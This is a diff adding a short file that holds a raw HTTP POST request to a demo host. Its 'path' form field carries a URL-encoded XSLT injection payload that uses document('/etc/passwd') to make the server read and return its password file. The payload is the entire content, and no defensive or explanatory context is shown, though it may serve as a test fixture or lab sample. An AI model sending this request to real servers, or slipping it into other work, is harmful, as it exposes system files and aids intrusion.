@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 79
+Connection: close
+
+path=%3Cxsl%3Avalue-of+select%3D%22document%28%27%2Fetc%2Fpasswd%27%29%22%2F%3E
